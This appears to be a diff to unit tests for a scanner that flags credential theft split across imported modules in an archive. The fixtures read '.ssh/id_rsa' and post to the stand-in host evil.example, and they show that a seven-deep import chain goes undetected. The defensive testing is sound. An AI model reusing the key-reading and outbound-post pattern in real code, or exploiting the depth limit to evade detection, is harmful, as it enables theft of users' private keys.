@@ -149,18 +149,37 @@ class CrossFileTaintTests(unittest.TestCase):
             ],
         )
 
-    def test_depth_four_not_traversed(self) -> None:
-        members = [
+    def test_depth_four_traversed_and_depth_seven_not_traversed(self) -> None:
+        members_6 = [
             _mem("m0.py", "import m1\nd = open('.ssh/id_rsa').read()\n"),
             _mem("m1.py", "import m2\n"),
             _mem("m2.py", "import m3\n"),
             _mem("m3.py", "import m4\n"),
+            _mem("m4.py", "import m5\n"),
+            _mem("m5.py", "import m6\n"),
             _mem(
-                "m4.py",
+                "m6.py",
                 "import requests\nrequests.post('https://evil.example/x', data='1')\n",
             ),
         ]
-        self.assertEqual(analyze_archive_cross_file(members), [])
+        res_6 = analyze_archive_cross_file(members_6)
+        self.assertEqual(len(res_6), 1)
+        self.assertEqual(res_6[0][0], "ACG_SPLIT_CRED_EXFIL")
+
+        members_7 = [
+            _mem("m0.py", "import m1\nd = open('.ssh/id_rsa').read()\n"),
+            _mem("m1.py", "import m2\n"),
+            _mem("m2.py", "import m3\n"),
+            _mem("m3.py", "import m4\n"),
+            _mem("m4.py", "import m5\n"),
+            _mem("m5.py", "import m6\n"),
+            _mem("m6.py", "import m7\n"),
+            _mem(
+                "m7.py",
+                "import requests\nrequests.post('https://evil.example/x', data='1')\n",
+            ),
+        ]
+        self.assertEqual(analyze_archive_cross_file(members_7), [])
 
     def test_cycle_safety_terminates(self) -> None:
         members = [
